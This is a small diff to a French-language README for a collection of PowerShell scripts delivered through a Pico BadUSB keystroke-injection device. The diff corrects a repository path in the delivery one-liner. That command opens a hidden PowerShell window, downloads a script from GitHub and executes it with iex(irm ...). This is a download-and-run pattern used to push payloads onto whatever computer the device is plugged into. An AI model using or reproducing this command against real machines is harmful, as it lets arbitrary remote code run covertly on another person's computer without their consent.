@@ -6,7 +6,7 @@ Scripts PowerShell executes a distance par le [Pico BadUSB](https://github.com/I
 
 Les scripts sont telecharges et executes via :
 ```powershell
-powershell -w 1 -c "iex(irm https://raw.github.com/IziPop/script/main/NOM.ps1)"
+powershell -w 1 -c "iex(irm https://raw.github.com/IziPop/scripts/main/NOM.ps1)"
 ```
 
 ## Scripts disponibles
